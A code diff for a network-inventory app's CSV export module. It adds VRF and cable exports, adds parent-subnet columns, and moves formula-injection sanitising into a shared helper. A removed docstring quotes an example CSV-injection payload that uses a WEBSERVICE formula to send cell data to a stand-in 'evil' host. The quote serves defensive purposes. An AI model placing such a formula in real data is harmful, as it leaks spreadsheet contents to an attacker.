@@ -16,8 +16,9 @@ from typing import Any
 
 from sqlalchemy import select
 from sqlalchemy.ext.asyncio import AsyncSession
-from sqlalchemy.orm import selectinload
+from sqlalchemy.orm import aliased, selectinload
 
+from app.models.cable import Cable
 from app.models.core import Room, Site
 from app.models.device import Device
 from app.models.ip import Ip
@@ -27,42 +28,34 @@ from app.models.subnet import Subnet
 from app.models.switch import Switch
 from app.models.user import AuditLog, User
 from app.models.vlan import Vlan
+from app.models.vrf import Vrf
+from app.services.csv_formula import guard_cell
 from app.services.errors import business_rule
 
 ENTITIES = (
     "sites",
     "rooms",
     "vlans",
+    "vrfs",
     "subnets",
     "ips",
     "devices",
     "switches",
     "ports",
     "links",
+    "cables",
 )
-
-
-# Leading characters Excel / LibreOffice / Google Sheets interpret as the
-# start of a formula (OWASP "CSV injection"). `\t` and `\r` are included
-# because spreadsheets strip them and evaluate what follows.
-_FORMULA_PREFIXES = ("=", "+", "-", "@", "\t", "\r")
 
 
 def _sanitize_cell(value: str) -> str:
     """Neutralise spreadsheet formula injection (OWASP convention).
 
-    A cell starting with `=`, `+`, `-`, `@`, tab or CR gets a leading
-    single quote, which spreadsheets treat as "literal text" marker. Free
-    text fields (name, description, notes, ...) are the attack surface —
-    a device named `=WEBSERVICE("http://evil/?"&A1)` would otherwise
-    execute when an operator opens the export in Excel. Structured
-    columns (CIDR, IP, MAC, codes, numbers, ISO dates) never start with
-    one of these characters, so they round-trip through export → import
-    unchanged.
+    Delegates to `csv_formula.guard_cell`, whose inverse the importer applies
+    to every cell so guarded values round-trip. Structured columns (CIDR, IP,
+    MAC, codes, numbers, ISO dates) never start with a formula character, so
+    only free text (name, description, notes, ...) is ever prefixed.
     """
-    if value and value.startswith(_FORMULA_PREFIXES):
-        return "'" + value
-    return value
+    return guard_cell(value)
 
 
 def _line(writer: Any, buffer: io.StringIO, cells: list[str]) -> str:
@@ -141,6 +134,16 @@ async def stream_export(db: AsyncSession, entity: str) -> AsyncIterator[str]:
                 ],
             )
 
+    elif entity == "vrfs":
+        yield "﻿" + _line(writer, buf, ["name", "rd", "description"])
+        rows = (await db.execute(select(Vrf).order_by(Vrf.name))).scalars().all()
+        for vrf in rows:
+            yield _line(
+                writer,
+                buf,
+                [vrf.name, _str_or_empty(vrf.rd), _str_or_empty(vrf.description)],
+            )
+
     elif entity == "subnets":
         yield "﻿" + _line(
             writer,
@@ -148,15 +151,23 @@ async def stream_export(db: AsyncSession, entity: str) -> AsyncIterator[str]:
             [
                 "cidr", "gateway", "vlan_id", "site_code", "description",
                 "dhcp_enabled", "dhcp_range_start", "dhcp_range_end",
+                "vrf", "parent_subnet",
             ],
         )
+        # Natural keys, never raw ids: the VRF by name, the parent by CIDR
+        # (the importer resolves the parent inside the row's own VRF).
+        parent = aliased(Subnet)
         subnets_q = (
-            select(Subnet, Site.code, Vlan.vlan_id)
+            select(Subnet, Site.code, Vlan.vlan_id, Vrf.name, parent.cidr)
             .join(Site, Subnet.site_id == Site.id)
             .outerjoin(Vlan, Subnet.vlan_id == Vlan.id)
+            .outerjoin(Vrf, Subnet.vrf_id == Vrf.id)
+            .outerjoin(parent, Subnet.parent_subnet_id == parent.id)
             .order_by(Subnet.cidr)
         )
-        for subnet, site_code, vlan_public_id in (await db.execute(subnets_q)).all():
+        for subnet, site_code, vlan_public_id, vrf_name, parent_cidr in (
+            await db.execute(subnets_q)
+        ).all():
             yield _line(
                 writer,
                 buf,
@@ -169,6 +180,8 @@ async def stream_export(db: AsyncSession, entity: str) -> AsyncIterator[str]:
                     _bool_or_empty(subnet.dhcp_enabled),
                     _str_or_empty(subnet.dhcp_range_start),
                     _str_or_empty(subnet.dhcp_range_end),
+                    _str_or_empty(vrf_name),
+                    _str_or_empty(parent_cidr),
                 ],
             )
 
@@ -345,6 +358,58 @@ async def stream_export(db: AsyncSession, entity: str) -> AsyncIterator[str]:
                     link.link_type.value if hasattr(link.link_type, "value") else str(link.link_type),
                     _str_or_empty(link.speed_mbps),
                     _str_or_empty(link.description),
+                ],
+            )
+
+    elif entity == "cables":
+        yield "﻿" + _line(
+            writer,
+            buf,
+            [
+                "label", "switch_a", "port_a", "switch_b", "port_b", "length_m",
+                "color", "vendor", "part_number", "serial", "installed_on",
+                "last_tested_on", "notes",
+            ],
+        )
+        cPort_a = Port.__table__.alias("cport_a")
+        cPort_b = Port.__table__.alias("cport_b")
+        cSwitch_a = Switch.__table__.alias("cswitch_a")
+        cSwitch_b = Switch.__table__.alias("cswitch_b")
+        # Outer joins keep cables in stock (`link_id IS NULL`) — their four
+        # endpoint columns are simply blank.
+        cables_q = (
+            select(
+                Cable,
+                cSwitch_a.c.name,
+                cPort_a.c.number,
+                cSwitch_b.c.name,
+                cPort_b.c.number,
+            )
+            .outerjoin(Link, Cable.link_id == Link.id)
+            .outerjoin(cPort_a, Link.port_a_id == cPort_a.c.id)
+            .outerjoin(cSwitch_a, cPort_a.c.switch_id == cSwitch_a.c.id)
+            .outerjoin(cPort_b, Link.port_b_id == cPort_b.c.id)
+            .outerjoin(cSwitch_b, cPort_b.c.switch_id == cSwitch_b.c.id)
+            .order_by(Cable.id)
+        )
+        for cable, sa, pa, sb, pb in (await db.execute(cables_q)).all():
+            yield _line(
+                writer,
+                buf,
+                [
+                    _str_or_empty(cable.label),
+                    _str_or_empty(sa),
+                    _str_or_empty(pa),
+                    _str_or_empty(sb),
+                    _str_or_empty(pb),
+                    _str_or_empty(cable.length_m),
+                    _str_or_empty(cable.color),
+                    _str_or_empty(cable.vendor),
+                    _str_or_empty(cable.part_number),
+                    _str_or_empty(cable.serial),
+                    _str_or_empty(cable.installed_on),
+                    _str_or_empty(cable.last_tested_on),
+                    _str_or_empty(cable.notes),
                 ],
             )
 
